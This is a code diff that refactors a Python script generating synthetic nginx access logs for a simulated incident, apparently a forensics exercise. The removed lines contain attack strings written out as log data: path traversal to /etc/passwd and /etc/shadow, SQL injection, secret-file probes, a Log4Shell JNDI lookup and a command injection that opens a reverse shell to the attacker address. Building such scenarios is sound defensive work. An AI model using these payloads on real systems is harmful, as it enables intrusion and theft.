@@ -10,55 +10,10 @@
 """
 import json
 import random
-from datetime import datetime, timedelta, timezone
-from pathlib import Path
+from datetime import timedelta
 
-out = Path(__file__).resolve().parent.parent
-random.seed(17)
-DAY = datetime(2026, 12, 17, tzinfo=timezone.utc)
-ATTACKER = '203.0.113.66'
-ADMIN = '192.0.2.10'
-POD_IP = '10.244.1.23'
-POD = 'countryinfo-7d9f8b6c5d-x2k4p'
-NODE = 'worker-1'
-CONTAINER_ID = '3f1c9e8a7b6d'
+from incident import ADMIN, ATTACKER, CONTAINER_ID, NODE, POD, POD_IP, at, iso, jsonl, out, requests, write_lines
 
-
-def at(hour, minute, second=0, ms=0):
-    return DAY + timedelta(hours=hour, minutes=minute, seconds=second, milliseconds=ms)
-
-
-def iso(t):
-    return t.isoformat(timespec='milliseconds').replace('+00:00', 'Z')
-
-
-def write_lines(name, lines):
-    (out / name).write_text(''.join(line + '\n' for line in lines))
-
-
-def jsonl(name, records):
-    write_lines(name, [json.dumps(record, separators=(',', ':')) for record in records])
-
-
-# nginx access log, combined format
-requests = []
-for i in range(40):
-    t = at(8, 0, i * 13)
-    path = random.choice(['/', '/data/countryinfo.json', '/favicon.ico', '/data/countryinfo.csv'])
-    requests.append((t, f'198.51.100.{random.randint(2, 250)}', 'GET', path, 200, random.randint(200, 5000), 'Mozilla/5.0 (X11; Linux x86_64) Firefox/146.0'))
-attacks = [
-    ('GET', '/../../../../etc/passwd', 400),
-    ('GET', '/data/..%2f..%2f..%2fetc%2fshadow', 404),
-    ('GET', "/user?name=' OR '1'='1", 500),
-    ('GET', '/.env', 404),
-    ('GET', '/.git/config', 404),
-    ('GET', '/wp-login.php', 404),
-]
-for i, (method, path, status) in enumerate(attacks):
-    requests.append((at(8, 10, i * 7), ATTACKER, method, path, status, 153, 'sqlmap/1.9#stable (https://sqlmap.org)'))
-requests.append((at(8, 11, 30), ATTACKER, 'GET', '/', 200, 612, '${jndi:ldap://203.0.113.66:1389/a}'))
-requests.append((at(8, 12, 5), ATTACKER, 'GET', f'/ping?host=127.0.0.1;sh%20-i%20>%26%20/dev/tcp/{ATTACKER}/4444%200>%261', 200, 0, 'curl/8.11.0'))
-requests.sort()
 write_lines('nginx_access.log', [
     f'{ip} - - [{t.strftime("%d/%b/%Y:%H:%M:%S +0000")}] "{method} {path} HTTP/1.1" {status} {size} "-" "{agent}"'
     for t, ip, method, path, status, size, agent in requests
